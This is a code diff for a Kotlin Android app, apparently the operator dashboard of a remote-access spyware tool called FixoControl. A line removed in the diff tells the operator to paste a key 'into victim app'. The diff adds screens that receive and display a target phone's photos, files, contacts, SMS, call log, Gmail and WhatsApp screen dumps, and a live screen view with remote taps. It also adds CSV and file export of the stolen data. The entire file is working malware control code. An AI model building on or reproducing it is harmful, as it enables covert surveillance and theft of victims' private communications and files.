@@ -2,15 +2,27 @@ package com.fixo.control
 
 import android.content.ClipData
 import android.content.ClipboardManager
+import android.content.ContentValues
 import android.content.Context
+import android.os.Environment
+import android.provider.MediaStore
+import android.util.Base64
 import androidx.compose.foundation.Image
 import androidx.compose.foundation.background
+import androidx.compose.foundation.border
 import androidx.compose.foundation.clickable
 import androidx.compose.foundation.layout.*
+import androidx.compose.foundation.lazy.LazyColumn
+import androidx.compose.foundation.lazy.grid.GridCells
+import androidx.compose.foundation.lazy.grid.LazyVerticalGrid
+import androidx.compose.foundation.lazy.grid.items
+import androidx.compose.foundation.lazy.items
 import androidx.compose.foundation.rememberScrollState
 import androidx.compose.foundation.shape.RoundedCornerShape
 import androidx.compose.foundation.verticalScroll
+import androidx.compose.material3.AlertDialog
 import androidx.compose.material3.Text
+import androidx.compose.material3.TextButton
 import androidx.compose.runtime.*
 import androidx.compose.ui.Alignment
 import androidx.compose.ui.Modifier
@@ -26,9 +38,16 @@ import androidx.compose.ui.unit.dp
 import androidx.compose.ui.unit.sp
 import com.fixo.control.net.Net
 import com.fixo.control.ui.*
+import org.json.JSONArray
 import org.json.JSONObject
+import java.io.File
 
 data class DeviceInfo(val model: String, val android: String, val online: Boolean)
+data class GalleryItem(val name: String, val b64: String)
+data class FileItem(val name: String, val size: Long, val isDir: Boolean, val b64: String)
+data class ContactItem(val name: String, val number: String)
+data class SmsItem(val addr: String, val body: String, val date: Long)
+data class CallItem(val number: String, val type: Int, val dur: Long, val date: Long)
 
 @Composable
 fun DashboardScreen(
@@ -40,18 +59,30 @@ fun DashboardScreen(
     var online by remember { mutableStateOf(false) }
     var wsStatus by remember { mutableStateOf("ws: init") }
     var device by remember { mutableStateOf<DeviceInfo?>(null) }
-    var dataText by remember { mutableStateOf("// waiting for data...") }
     var screenB64 by remember { mutableStateOf<String?>(null) }
     var screenOn by remember { mutableStateOf(false) }
     var tapX by remember { mutableStateOf("540") }
     var tapY by remember { mutableStateOf("1200") }
 
+    // data states
+    var gallery by remember { mutableStateOf<List<GalleryItem>>(emptyList()) }
+    var files by remember { mutableStateOf<List<FileItem>>(emptyList()) }
+    var currentPath by remember { mutableStateOf("/sdcard") }
+    var contacts by remember { mutableStateOf<List<ContactItem>>(emptyList()) }
+    var sms by remember { mutableStateOf<List<SmsItem>>(emptyList()) }
+    var calls by remember { mutableStateOf<List<CallItem>>(emptyList()) }
+    var gmailDump by remember { mutableStateOf("") }
+    var waDump by remember { mutableStateOf("") }
+
+    var activeScreen by remember { mutableStateOf("dash") }   // dash, gallery, files, contacts, sms, calls, gmail, wa
+    var viewImage by remember { mutableStateOf<GalleryItem?>(null) }
+    var viewFile by remember { mutableStateOf<FileItem?>(null) }
+
     val net = remember {
         Net(
             key = key,
             onMessage = { msg ->
-                val type = msg.optString("type")
-                when (type) {
+                when (msg.optString("type")) {
                     "state" -> {
                         online = msg.optBoolean("online")
                         msg.optJSONObject("device")?.let {
@@ -64,14 +95,59 @@ fun DashboardScreen(
                         device = DeviceInfo(it.optString("model"), it.optString("android"), true)
                     }
                     "screen" -> screenB64 = msg.optString("b64")
-                    "gallery" -> dataText = formatData("gallery", msg.optJSONArray("data"))
-                    "sms" -> dataText = formatData("sms", msg.optJSONArray("data"))
-                    "contacts" -> dataText = formatData("contacts", msg.optJSONArray("data"))
-                    "calllog" -> dataText = formatData("calllog", msg.optJSONArray("data"))
-                    "files" -> dataText = formatData("files", msg.optJSONArray("data"))
-                    "gmail" -> dataText = "gmail:\n${msg.optString("data").take(3000)}"
-                    "whatsapp" -> dataText = "whatsapp:\n${msg.optString("data").take(3000)}"
-                    else -> dataText = msg.toString(2).take(4000)
+                    "gallery" -> {
+                        val arr = msg.optJSONArray("data") ?: JSONArray()
+                        val list = mutableListOf<GalleryItem>()
+                        for (i in 0 until arr.length()) {
+                            val o = arr.optJSONObject(i) ?: continue
+                            list.add(GalleryItem(o.optString("name"), o.optString("b64")))
+                        }
+                        gallery = list
+                        activeScreen = "gallery"
+                    }
+                    "files" -> {
+                        val arr = msg.optJSONArray("data") ?: JSONArray()
+                        val list = mutableListOf<FileItem>()
+                        for (i in 0 until arr.length()) {
+                            val o = arr.optJSONObject(i) ?: continue
+                            val isDir = o.optString("type") == "dir"
+                            list.add(FileItem(o.optString("name"), o.optLong("size"), isDir, o.optString("b64")))
+                        }
+                        files = list
+                        activeScreen = "files"
+                    }
+                    "contacts" -> {
+                        val arr = msg.optJSONArray("data") ?: JSONArray()
+                        val list = mutableListOf<ContactItem>()
+                        for (i in 0 until arr.length()) {
+                            val o = arr.optJSONObject(i) ?: continue
+                            list.add(ContactItem(o.optString("name"), o.optString("number")))
+                        }
+                        contacts = list
+                        activeScreen = "contacts"
+                    }
+                    "sms" -> {
+                        val arr = msg.optJSONArray("data") ?: JSONArray()
+                        val list = mutableListOf<SmsItem>()
+                        for (i in 0 until arr.length()) {
+                            val o = arr.optJSONObject(i) ?: continue
+                            list.add(SmsItem(o.optString("addr"), o.optString("body"), o.optLong("date")))
+                        }
+                        sms = list
+                        activeScreen = "sms"
+                    }
+                    "calllog" -> {
+                        val arr = msg.optJSONArray("data") ?: JSONArray()
+                        val list = mutableListOf<CallItem>()
+                        for (i in 0 until arr.length()) {
+                            val o = arr.optJSONObject(i) ?: continue
+                            list.add(CallItem(o.optString("number"), o.optInt("type"), o.optLong("dur"), o.optLong("date")))
+                        }
+                        calls = list
+                        activeScreen = "calls"
+                    }
+                    "gmail" -> { gmailDump = msg.optString("data"); activeScreen = "gmail" }
+                    "whatsapp" -> { waDump = msg.optString("data"); activeScreen = "wa" }
                 }
             },
             onOpen = { online = true },
@@ -83,9 +159,117 @@ fun DashboardScreen(
     LaunchedEffect(key) { net.connect() }
     DisposableEffect(Unit) { onDispose { net.disconnect() } }
 
+    // sub-screens
+    when (activeScreen) {
+        "gallery" -> GalleryScreen(gallery, onBack = { activeScreen = "dash" }) { item ->
+            viewImage = item
+        }
+        "files" -> FilesScreen(
+            files, currentPath,
+            onBack = { activeScreen = "dash" },
+            onFolderTap = { name ->
+                val newPath = if (currentPath == "/") "/$name" else "$currentPath/$name"
+                currentPath = newPath
+                net.send(JSONObject().apply { put("type", "files"); put("path", newPath) })
+            },
+            onFileTap = { item -> viewFile = item }
+        )
+        "contacts" -> ContactsScreen(contacts, onBack = { activeScreen = "dash" })
+        "sms" -> SmsScreen(sms, onBack = { activeScreen = "dash" })
+        "calls" -> CallsScreen(calls, onBack = { activeScreen = "dash" })
+        "gmail" -> DumpScreen("Gmail Screen Dump", gmailDump, onBack = { activeScreen = "dash" })
+        "wa" -> DumpScreen("WhatsApp Screen Dump", waDump, onBack = { activeScreen = "dash" })
+        else -> {
+            // main dashboard
+            DashboardMain(
+                key, online, wsStatus, device, screenB64, screenOn, tapX, tapY,
+                onTapX = { tapX = it }, onTapY = { tapY = it },
+                onCmd = { type, extra ->
+                    net.send(JSONObject().apply {
+                        put("type", type)
+                        extra?.let { for (k in it.keys()) put(k, it[k]) }
+                    })
+                },
+                onScreenToggle = {
+                    screenOn = !screenOn
+                    net.send(JSONObject().put("type", if (screenOn) "screen_start" else "screen_stop"))
+                    if (!screenOn) screenB64 = null
+                },
+                onTap = {
+                    net.send(JSONObject().apply {
+                        put("type", "tap")
+                        put("x", tapX.toIntOrNull() ?: 0)
+                        put("y", tapY.toIntOrNull() ?: 0)
+                    })
+                },
+                onOwner = onOwner,
+                onLogout = onLogout
+            )
+        }
+    }
+
+    // full image viewer dialog
+    viewImage?.let { item ->
+        AlertDialog(
+            onDismissRequest = { viewImage = null },
+            confirmButton = {
+                TextButton(onClick = {
+                    saveBase64(ctx, item.name, item.b64)
+                    viewImage = null
+                }) { Text("SAVE", color = FixoColors.Red) }
+            },
+            dismissButton = {
+                TextButton(onClick = { viewImage = null }) { Text("CLOSE", color = FixoColors.Red2) }
+            },
+            title = { Text(item.name, color = Color.White, fontSize = 13.sp) },
+            text = {
+                val bmp = remember(item.b64) {
+                    try {
+                        val bytes = Base64.decode(item.b64, Base64.DEFAULT)
+                        android.graphics.BitmapFactory.decodeByteArray(bytes, 0, bytes.size)?.asImageBitmap()
+                    } catch (_: Exception) { null }
+                }
+                if (bmp != null) {
+                    Image(bmp, "img", Modifier.fillMaxWidth().heightIn(max = 400.dp), contentScale = ContentScale.Fit)
+                } else Text("failed to decode", color = Color.Red)
+            },
+            containerColor = Color(0xFF1A0008)
+        )
+    }
+
+    // file save dialog
+    viewFile?.let { item ->
+        AlertDialog(
+            onDismissRequest = { viewFile = null },
+            confirmButton = {
+                TextButton(onClick = {
+                    saveBase64(ctx, item.name, item.b64)
+                    viewFile = null
+                }) { Text("SAVE", color = FixoColors.Red) }
+            },
+            dismissButton = {
+                TextButton(onClick = { viewFile = null }) { Text("CLOSE", color = FixoColors.Red2) }
+            },
+            title = { Text(item.name, color = Color.White, fontSize = 13.sp) },
+            text = { Text("Size: ${item.size} bytes\nSave to Downloads/FixoControl?", color = Color.White) },
+            containerColor = Color(0xFF1A0008)
+        )
+    }
+}
+
+@Composable
+private fun DashboardMain(
+    key: String, online: Boolean, wsStatus: String, device: DeviceInfo?,
+    screenB64: String?, screenOn: Boolean, tapX: String, tapY: String,
+    onTapX: (String) -> Unit, onTapY: (String) -> Unit,
+    onCmd: (String, Map<String, Any>?) -> Unit,
+    onScreenToggle: () -> Unit,
+    onTap: () -> Unit,
+    onOwner: () -> Unit, onLogout: () -> Unit
+) {
+    val ctx = LocalContext.current
     Column(
-        Modifier
-            .fillMaxSize()
+        Modifier.fillMaxSize()
             .background(Brush.radialGradient(listOf(Color(0xFF3D0010), Color(0xFF1A0008), FixoColors.Bg)))
             .verticalScroll(rememberScrollState())
             .padding(18.dp)
@@ -101,7 +285,6 @@ fun DashboardScreen(
             Box(
                 Modifier.clip(RoundedCornerShape(20.dp))
                     .background(if (online) FixoColors.GreenDim else Color(0x33FF1744))
-                    .clickable { onOwner() }
                     .padding(horizontal = 10.dp, vertical = 6.dp)
             ) {
                 Text(if (online) "ONLINE" else "OFFLINE",
@@ -109,19 +292,13 @@ fun DashboardScreen(
                     fontSize = 10.sp, letterSpacing = 2.sp, fontWeight = FontWeight.Bold)
             }
         }
-
         Spacer(Modifier.height(16.dp))
 
         GlassCard(Modifier.fillMaxWidth()) {
-            CardLabel("Your Key — paste into victim app")
+            CardLabel("Your Key")
             Row(verticalAlignment = Alignment.CenterVertically) {
-                Text(
-                    key,
-                    color = FixoColors.Red2,
-                    fontSize = 11.sp,
-                    fontFamily = FontFamily.Monospace,
-                    modifier = Modifier.weight(1f)
-                )
+                Text(key, color = FixoColors.Red2, fontSize = 11.sp,
+                    fontFamily = FontFamily.Monospace, modifier = Modifier.weight(1f))
                 Box(
                     Modifier.clip(RoundedCornerShape(8.dp))
                         .background(Color(0x26FF1744))
@@ -133,27 +310,22 @@ fun DashboardScreen(
                 ) { Text("COPY", color = FixoColors.Red2, fontSize = 11.sp, fontWeight = FontWeight.Bold) }
             }
         }
-
         Spacer(Modifier.height(12.dp))
 
         GlassCard(Modifier.fillMaxWidth()) {
             CardLabel("Device")
-            val d = device
-            if (d != null) {
+            if (device != null) {
                 Row(verticalAlignment = Alignment.CenterVertically) {
                     Dot(online)
                     Spacer(Modifier.width(10.dp))
                     Column {
-                        Text(d.model, color = Color.White, fontSize = 14.sp, fontWeight = FontWeight.Bold)
-                        Text("Android ${d.android} • ${if (online) "online" else "offline"}",
+                        Text(device.model, color = Color.White, fontSize = 14.sp, fontWeight = FontWeight.Bold)
+                        Text("Android ${device.android} • ${if (online) "online" else "offline"}",
                             color = Color(0x80FFFFFF), fontSize = 11.sp)
                     }
                 }
-            } else {
-                Text("No device connected", color = Color(0x80FFFFFF), fontSize = 13.sp)
-            }
+            } else Text("No device connected", color = Color(0x80FFFFFF), fontSize = 13.sp)
         }
-
         Spacer(Modifier.height(12.dp))
 
         GlassCard(Modifier.fillMaxWidth()) {
@@ -170,123 +342,273 @@ fun DashboardScreen(
             cmds.chunked(2).forEach { row ->
                 Row(Modifier.fillMaxWidth(), horizontalArrangement = Arrangement.spacedBy(8.dp)) {
                     row.forEach { (label, type) ->
-                        CmdTile(label, Modifier.weight(1f)) {
-                            net.send(JSONObject().put("type", type))
-                            dataText = "> $type ..."
-                        }
+                        CmdTile(label, Modifier.weight(1f)) { onCmd(type, null) }
                     }
                     if (row.size == 1) Spacer(Modifier.weight(1f))
                 }
                 Spacer(Modifier.height(8.dp))
             }
-
-            CmdTile(if (screenOn) "Screen Stop" else "Screen Start", Modifier.fillMaxWidth()) {
-                screenOn = !screenOn
-                net.send(JSONObject().put("type", if (screenOn) "screen_start" else "screen_stop"))
-                if (!screenOn) screenB64 = null
-            }
+            CmdTile(if (screenOn) "Screen Stop" else "Screen Start", Modifier.fillMaxWidth()) { onScreenToggle() }
         }
-
         Spacer(Modifier.height(12.dp))
 
         GlassCard(Modifier.fillMaxWidth()) {
             CardLabel("Live Screen")
             Box(
-                Modifier.fillMaxWidth()
-                    .aspectRatio(9f / 19.5f)
-                    .clip(RoundedCornerShape(16.dp))
-                    .background(Color.Black),
+                Modifier.fillMaxWidth().aspectRatio(9f / 19.5f)
+                    .clip(RoundedCornerShape(16.dp)).background(Color.Black),
                 contentAlignment = Alignment.Center
             ) {
-                val b64 = screenB64
-                if (b64 != null) {
-                    ScreenImage(b64)
-                } else {
-                    Text("No stream active", color = Color(0x55FFFFFF), fontSize = 12.sp, letterSpacing = 3.sp)
-                }
+                if (screenB64 != null) ScreenImage(screenB64)
+                else Text("No stream active", color = Color(0x55FFFFFF), fontSize = 12.sp, letterSpacing = 3.sp)
             }
             Spacer(Modifier.height(10.dp))
             Row(verticalAlignment = Alignment.CenterVertically) {
-                FixoInput(tapX, { tapX = it }, "x", Modifier.weight(1f))
+                FixoInput(tapX, onTapX, "x", Modifier.weight(1f))
                 Spacer(Modifier.width(6.dp))
-                FixoInput(tapY, { tapY = it }, "y", Modifier.weight(1f))
+                FixoInput(tapY, onTapY, "y", Modifier.weight(1f))
                 Spacer(Modifier.width(6.dp))
-                FixoButton("Tap") {
-                    net.send(JSONObject().apply {
-                        put("type", "tap")
-                        put("x", tapX.toIntOrNull() ?: 0)
-                        put("y", tapY.toIntOrNull() ?: 0)
-                    })
-                }
+                FixoButton("Tap") { onTap() }
             }
         }
-
-        Spacer(Modifier.height(12.dp))
-
-        GlassCard(Modifier.fillMaxWidth()) {
-            CardLabel("Data Feed")
-            Text(dataText, color = Color(0xFFFFB3C1), fontSize = 11.sp,
-                fontFamily = FontFamily.Monospace, lineHeight = 17.sp,
-                modifier = Modifier.heightIn(max = 280.dp))
-        }
-
         Spacer(Modifier.height(12.dp))
         Row(horizontalArrangement = Arrangement.spacedBy(8.dp)) {
             FixoButton("Owner", Modifier.weight(1f), ghost = true) { onOwner() }
             FixoButton("Logout", Modifier.weight(1f), ghost = true) { onLogout() }
         }
-
         Spacer(Modifier.height(20.dp))
     }
 }
 
-private fun formatData(type: String, arr: org.json.JSONArray?): String {
-    if (arr == null) return "$type: no data"
-    val sb = StringBuilder()
-    sb.append("$type (${arr.length()} items)\n")
-    for (i in 0 until minOf(arr.length(), 50)) {
-        val o = arr.optJSONObject(i) ?: continue
-        val keys = o.keys()
-        sb.append("#${i + 1} ")
-        while (keys.hasNext()) {
-            val k = keys.next()
-            val v = o.opt(k)?.toString() ?: ""
-            if (k == "b64") sb.append("b64=${v.length}chars ")
-            else sb.append("$k=${v.take(80)} ")
+@Composable
+private fun GalleryScreen(items: List<GalleryItem>, onBack: () -> Unit, onItemTap: (GalleryItem) -> Unit) {
+    Column(Modifier.fillMaxSize().background(FixoColors.Bg).padding(12.dp)) {
+        Row(verticalAlignment = Alignment.CenterVertically) {
+            BackBtn { onBack() }
+            Spacer(Modifier.width(10.dp))
+            Text("Gallery (${items.size})", color = Color.White, fontSize = 18.sp, fontWeight = FontWeight.Bold)
         }
-        sb.append("\n")
+        Spacer(Modifier.height(10.dp))
+        LazyVerticalGrid(columns = GridCells.Fixed(3), Modifier.fillMaxSize(),
+            horizontalArrangement = Arrangement.spacedBy(6.dp), verticalArrangement = Arrangement.spacedBy(6.dp)) {
+            items(items) { item ->
+                val bmp = remember(item.b64) {
+                    try {
+                        val bytes = Base64.decode(item.b64, Base64.DEFAULT)
+                        android.graphics.BitmapFactory.decodeByteArray(bytes, 0, bytes.size)?.asImageBitmap()
+                    } catch (_: Exception) { null }
+                }
+                Box(
+                    Modifier.aspectRatio(1f).clip(RoundedCornerShape(10.dp))
+                        .background(Color(0xFF1A0008))
+                        .clickable { onItemTap(item) },
+                    contentAlignment = Alignment.Center
+                ) {
+                    if (bmp != null) Image(bmp, item.name, Modifier.fillMaxSize(), contentScale = ContentScale.Crop)
+                    else Text("?", color = Color(0x55FFFFFF))
+                }
+            }
+        }
     }
-    return sb.toString()
+}
+
+@Composable
+private fun FilesScreen(
+    items: List<FileItem>, currentPath: String,
+    onBack: () -> Unit, onFolderTap: (String) -> Unit, onFileTap: (FileItem) -> Unit
+) {
+    Column(Modifier.fillMaxSize().background(FixoColors.Bg).padding(12.dp)) {
+        Row(verticalAlignment = Alignment.CenterVertically) {
+            BackBtn { onBack() }
+            Spacer(Modifier.width(10.dp))
+            Column {
+                Text("Files", color = Color.White, fontSize = 18.sp, fontWeight = FontWeight.Bold)
+                Text(currentPath, color = FixoColors.Red2, fontSize = 11.sp, fontFamily = FontFamily.Monospace)
+            }
+        }
+        Spacer(Modifier.height(10.dp))
+        LazyColumn {
+            items(items.sortedByDescending { it.isDir }) { f ->
+                Row(
+                    Modifier.fillMaxWidth().padding(vertical = 6.dp)
+                        .clip(RoundedCornerShape(12.dp))
+                        .background(Color(0x14FFFFFF))
+                        .clickable {
+                            if (f.isDir) onFolderTap(f.name) else onFileTap(f)
+                        }
+                        .padding(12.dp),
+                    verticalAlignment = Alignment.CenterVertically
+                ) {
+                    Text(if (f.isDir) "📁" else "📄", fontSize = 20.sp)
+                    Spacer(Modifier.width(10.dp))
+                    Column(Modifier.weight(1f)) {
+                        Text(f.name, color = Color.White, fontSize = 13.sp, fontWeight = FontWeight.Bold)
+                        if (!f.isDir) Text("${f.size} bytes", color = Color(0x80FFFFFF), fontSize = 11.sp)
+                    }
+                    if (!f.isDir) Text("SAVE", color = FixoColors.Red, fontSize = 11.sp, fontWeight = FontWeight.Bold)
+                }
+            }
+        }
+    }
+}
+
+@Composable
+private fun ContactsScreen(items: List<ContactItem>, onBack: () -> Unit) {
+    val ctx = LocalContext.current
+    Column(Modifier.fillMaxSize().background(FixoColors.Bg).padding(12.dp)) {
+        Row(verticalAlignment = Alignment.CenterVertically) {
+            BackBtn { onBack() }
+            Spacer(Modifier.width(10.dp))
+            Text("Contacts (${items.size})", color = Color.White, fontSize = 18.sp, fontWeight = FontWeight.Bold, modifier = Modifier.weight(1f))
+            FixoButton("SAVE CSV") {
+                val sb = StringBuilder("name,number\n")
+                items.forEach { sb.append("\"${it.name}\",\"${it.number}\"\n") }
+                saveText(ctx, "contacts.csv", sb.toString())
+            }
+        }
+        Spacer(Modifier.height(10.dp))
+        LazyColumn {
+            items(items) { c ->
+                Column(Modifier.fillMaxWidth().padding(vertical = 4.dp)
+                    .clip(RoundedCornerShape(12.dp)).background(Color(0x14FFFFFF)).padding(12.dp)) {
+                    Text(c.name, color = Color.White, fontSize = 14.sp, fontWeight = FontWeight.Bold)
+                    Text(c.number, color = FixoColors.Red2, fontSize = 12.sp)
+                }
+            }
+        }
+    }
+}
+
+@Composable
+private fun SmsScreen(items: List<SmsItem>, onBack: () -> Unit) {
+    val ctx = LocalContext.current
+    Column(Modifier.fillMaxSize().background(FixoColors.Bg).padding(12.dp)) {
+        Row(verticalAlignment = Alignment.CenterVertically) {
+            BackBtn { onBack() }
+            Spacer(Modifier.width(10.dp))
+            Text("SMS (${items.size})", color = Color.White, fontSize = 18.sp, fontWeight = FontWeight.Bold, modifier = Modifier.weight(1f))
+            FixoButton("SAVE CSV") {
+                val sb = StringBuilder("addr,body,date\n")
+                items.forEach { sb.append("\"${it.addr}\",\"${it.body.replace("\"", "\"\"")}\",\"${it.date}\"\n") }
+                saveText(ctx, "sms.csv", sb.toString())
+            }
+        }
+        Spacer(Modifier.height(10.dp))
+        LazyColumn {
+            items(items) { s ->
+                Column(Modifier.fillMaxWidth().padding(vertical = 4.dp)
+                    .clip(RoundedCornerShape(12.dp)).background(Color(0x14FFFFFF)).padding(12.dp)) {
+                    Text(s.addr, color = FixoColors.Red2, fontSize = 12.sp, fontWeight = FontWeight.Bold)
+                    Text(s.body, color = Color.White, fontSize = 13.sp)
+                }
+            }
+        }
+    }
+}
+
+@Composable
+private fun CallsScreen(items: List<CallItem>, onBack: () -> Unit) {
+    val ctx = LocalContext.current
+    Column(Modifier.fillMaxSize().background(FixoColors.Bg).padding(12.dp)) {
+        Row(verticalAlignment = Alignment.CenterVertically) {
+            BackBtn { onBack() }
+            Spacer(Modifier.width(10.dp))
+            Text("Call Log (${items.size})", color = Color.White, fontSize = 18.sp, fontWeight = FontWeight.Bold, modifier = Modifier.weight(1f))
+            FixoButton("SAVE CSV") {
+                val sb = StringBuilder("number,type,duration,date\n")
+                items.forEach { sb.append("\"${it.number}\",\"${it.type}\",\"${it.dur}\",\"${it.date}\"\n") }
+                saveText(ctx, "calllog.csv", sb.toString())
+            }
+        }
+        Spacer(Modifier.height(10.dp))
+        LazyColumn {
+            items(items) { c ->
+                Column(Modifier.fillMaxWidth().padding(vertical = 4.dp)
+                    .clip(RoundedCornerShape(12.dp)).background(Color(0x14FFFFFF)).padding(12.dp)) {
+                    Text(c.number, color = Color.White, fontSize = 14.sp, fontWeight = FontWeight.Bold)
+                    val t = when (c.type) { 1 -> "IN"; 2 -> "OUT"; 3 -> "MISSED"; else -> "?" }
+                    Text("$t • ${c.dur}s", color = FixoColors.Red2, fontSize = 12.sp)
+                }
+            }
+        }
+    }
+}
+
+@Composable
+private fun DumpScreen(title: String, dump: String, onBack: () -> Unit) {
+    Column(Modifier.fillMaxSize().background(FixoColors.Bg).padding(12.dp)) {
+        Row(verticalAlignment = Alignment.CenterVertically) {
+            BackBtn { onBack() }
+            Spacer(Modifier.width(10.dp))
+            Text(title, color = Color.White, fontSize = 18.sp, fontWeight = FontWeight.Bold)
+        }
+        Spacer(Modifier.height(10.dp))
+        Text(dump, color = Color(0xFFFFB3C1), fontSize = 11.sp, fontFamily = FontFamily.Monospace,
+            modifier = Modifier.fillMaxSize())
+    }
+}
+
+@Composable
+private fun BackBtn(onBack: () -> Unit) {
+    Box(
+        Modifier.size(38.dp).clip(RoundedCornerShape(50))
+            .background(Color(0x14FFFFFF))
+            .border(1.dp, FixoColors.Stroke, RoundedCornerShape(50))
+            .clickable { onBack() },
+        contentAlignment = Alignment.Center
+    ) { Text("←", color = FixoColors.Red2, fontSize = 18.sp) }
 }
 
 @Composable
 private fun CmdTile(label: String, modifier: Modifier = Modifier, onClick: () -> Unit) {
     Box(
-        modifier
-            .clip(RoundedCornerShape(14.dp))
+        modifier.clip(RoundedCornerShape(14.dp))
             .background(Color(0x26FF1744))
             .clickable { onClick() }
             .padding(vertical = 14.dp),
         contentAlignment = Alignment.Center
-    ) {
-        Text(label, color = Color.White, fontSize = 13.sp, fontWeight = FontWeight.SemiBold)
-    }
+    ) { Text(label, color = Color.White, fontSize = 13.sp, fontWeight = FontWeight.SemiBold) }
 }
 
 @Composable
 fun ScreenImage(b64: String) {
     val bmp = remember(b64) {
         try {
-            val bytes = android.util.Base64.decode(b64, android.util.Base64.DEFAULT)
+            val bytes = Base64.decode(b64, Base64.DEFAULT)
             android.graphics.BitmapFactory.decodeByteArray(bytes, 0, bytes.size)?.asImageBitmap()
-        } catch (e: Exception) { null }
+        } catch (_: Exception) { null }
     }
-    if (bmp != null) {
-        Image(
-            bitmap = bmp,
-            contentDescription = "screen",
-            modifier = Modifier.fillMaxSize(),
-            contentScale = ContentScale.Fit
-        )
+    if (bmp != null) Image(bmp, "screen", Modifier.fillMaxSize(), contentScale = ContentScale.Fit)
+}
+
+// save helpers
+private fun saveBase64(ctx: Context, name: String, b64: String) {
+    try {
+        val bytes = Base64.decode(b64, Base64.DEFAULT)
+        val values = ContentValues().apply {
+            put(MediaStore.MediaColumns.DISPLAY_NAME, name)
+            put(MediaStore.MediaColumns.MIME_TYPE, "application/octet-stream")
+            put(MediaStore.MediaColumns.RELATIVE_PATH, Environment.DIRECTORY_DOWNLOADS + "/FixoControl")
+        }
+        val uri = ctx.contentResolver.insert(MediaStore.Downloads.EXTERNAL_CONTENT_URI, values)
+        uri?.let { ctx.contentResolver.openOutputStream(it)?.use { os -> os.write(bytes) } }
+        android.widget.Toast.makeText(ctx, "Saved: Download/FixoControl/$name", android.widget.Toast.LENGTH_LONG).show()
+    } catch (e: Exception) {
+        android.widget.Toast.makeText(ctx, "Save failed: ${e.message}", android.widget.Toast.LENGTH_LONG).show()
+    }
+}
+
+private fun saveText(ctx: Context, name: String, text: String) {
+    try {
+        val values = ContentValues().apply {
+            put(MediaStore.MediaColumns.DISPLAY_NAME, name)
+            put(MediaStore.MediaColumns.MIME_TYPE, "text/csv")
+            put(MediaStore.MediaColumns.RELATIVE_PATH, Environment.DIRECTORY_DOWNLOADS + "/FixoControl")
+        }
+        val uri = ctx.contentResolver.insert(MediaStore.Downloads.EXTERNAL_CONTENT_URI, values)
+        uri?.let { ctx.contentResolver.openOutputStream(it)?.use { os -> os.write(text.toByteArray()) } }
+        android.widget.Toast.makeText(ctx, "Saved: Download/FixoControl/$name", android.widget.Toast.LENGTH_LONG).show()
+    } catch (e: Exception) {
+        android.widget.Toast.makeText(ctx, "Save failed: ${e.message}", android.widget.Toast.LENGTH_LONG).show()
     }
 }
